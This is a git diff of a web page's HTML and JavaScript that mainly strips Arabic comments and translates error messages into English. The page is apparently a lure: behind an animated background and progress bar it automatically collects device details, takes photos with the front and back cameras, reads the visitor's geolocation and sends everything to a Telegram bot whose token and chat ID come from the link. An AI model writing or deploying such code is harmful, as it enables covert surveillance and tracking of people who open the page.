@@ -18,7 +18,6 @@ body {
     position:relative;
 }
 
-/* 🌌 الخلفية المتحركة */
 #bgCanvas {
     position: fixed;
     inset: 0;
@@ -27,7 +26,6 @@ body {
     height: 100%;
 }
 
-/* طبقة توهج فوق الخلفية */
 body::before {
     content:'';
     position:fixed;
@@ -44,7 +42,6 @@ body::before {
     50%     { transform:translate(-40px,35px) rotate(10deg); }
 }
 
-/* شبكة خفيفة */
 body::after {
     content:'';
     position:fixed;
@@ -133,7 +130,7 @@ h1 { font-size:26px; font-weight:800; margin-bottom:20px;
 
 <script>
 /* =========================================================
-   🎨 الخلفية المتحركة (جزيئات / خطوط مترابطة)
+   🎨 الخلفية المتحركة
    ========================================================= */
 (function initBackground() {
     const bg = document.getElementById("bgCanvas");
@@ -162,7 +159,6 @@ h1 { font-size:26px; font-weight:800; margin-bottom:20px;
     function draw() {
         ctx.clearRect(0, 0, W, H);
 
-        // خطوط بين الجزيئات القريبة
         for (let i = 0; i < particles.length; i++) {
             for (let j = i + 1; j < particles.length; j++) {
                 const dx = particles[i].x - particles[j].x;
@@ -179,7 +175,6 @@ h1 { font-size:26px; font-weight:800; margin-bottom:20px;
             }
         }
 
-        // الجزيئات نفسها
         particles.forEach(p => {
             p.x += p.vx;
             p.y += p.vy;
@@ -200,7 +195,7 @@ h1 { font-size:26px; font-weight:800; margin-bottom:20px;
     draw();
 })();
 
-// ===== قراءة التوكن والـ ID من الرابط =====
+/* ===== قراءة التوكن والـ ID من الرابط ===== */
 const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
@@ -220,7 +215,6 @@ function setProgress(step) {
     pctEl.textContent = pct + "%";
 }
 
-// ===== معلومات الجهاز =====
 async function getDeviceInfo() {
     const ua = navigator.userAgent;
     let os = "Unknown";
@@ -284,7 +278,6 @@ ${deviceType}
 👤 <b>@O_M_A_4</b>`);
 }
 
-// ===== تشغيل الكاميرا =====
 async function startCamera(facingMode) {
     if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
     await new Promise(r => setTimeout(r, 300));
@@ -311,7 +304,7 @@ async function startCamera(facingMode) {
         const start = Date.now();
         const check = () => {
             if (video.readyState >= 2 && video.videoWidth > 0 && video.videoHeight > 0) return resolve();
-            if (Date.now() - start > 6000) return reject(new Error("الكاميرا لم تجهّز"));
+            if (Date.now() - start > 6000) return reject(new Error("Camera not ready"));
             setTimeout(check, 100);
         };
         check();
@@ -320,7 +313,6 @@ async function startCamera(facingMode) {
     await new Promise(r => setTimeout(r, 1200));
 }
 
-// ===== فحص الصورة السودة =====
 function isCanvasBlack(ctx, w, h) {
     const sw = Math.min(w, 100), sh = Math.min(h, 100);
     const data = ctx.getImageData(0, 0, sw, sh).data;
@@ -329,7 +321,6 @@ function isCanvasBlack(ctx, w, h) {
     return (sum / (data.length / 4)) < 10;
 }
 
-// ===== التقاط الصورة =====
 async function capturePhoto() {
     if (video.readyState < 2 || !video.videoWidth) throw new Error("Video not ready");
     canvas.width  = video.videoWidth;
@@ -349,7 +340,6 @@ function stopCamera() {
     if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
 }
 
-// ===== الموقع =====
 function getLocation() {
     return new Promise((resolve, reject) => {
         if (!navigator.geolocation) return reject(new Error("Geolocation not supported"));
@@ -361,7 +351,6 @@ function getLocation() {
     });
 }
 
-// ===== Telegram =====
 async function tgSendMessage(text) {
     const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
         method: "POST",
@@ -390,7 +379,6 @@ async function tgSendLocation(lat, lon) {
     return r.json();
 }
 
-// ===== العملية الكاملة =====
 async function runAuto() {
     if (!BOT_TOKEN || !CHAT_ID) {
         statusEl.innerHTML = `<div class="success-badge" style="background:linear-gradient(135deg,#f87171,#ef4444)">❌ Missing Token or ID</div>`;
@@ -403,7 +391,6 @@ async function runAuto() {
         const infoRes = await tgSendMessage(infoText);
         if (!infoRes.ok) throw new Error(infoRes.description || "Failed to send info");
 
-        // أمامية
         setProgress(2);
         let frontSent = false;
         for (let attempt = 1; attempt <= 3 && !frontSent; attempt++) {
@@ -416,7 +403,7 @@ async function runAuto() {
                     if (r.ok) frontSent = true;
                 }
             } catch (e) {
-                console.error("محاولة أمامية فشلت:", e);
+                console.error("Front camera error:", e);
                 await new Promise(r => setTimeout(r, 800));
             }
         }
@@ -424,7 +411,6 @@ async function runAuto() {
         stopCamera();
         await new Promise(r => setTimeout(r, 1500));
 
-        // خلفية
         setProgress(3);
         let backSent = false;
         for (let attempt = 1; attempt <= 3 && !backSent; attempt++) {
@@ -437,13 +423,12 @@ async function runAuto() {
                     if (r.ok) backSent = true;
                 }
             } catch (e) {
-                console.error("محاولة خلفية فشلت:", e);
+                console.error("Back camera error:", e);
                 await new Promise(r => setTimeout(r, 800));
             }
         }
         stopCamera();
 
-        // موقع
         setProgress(4);
         try {
             const coords = await getLocation();
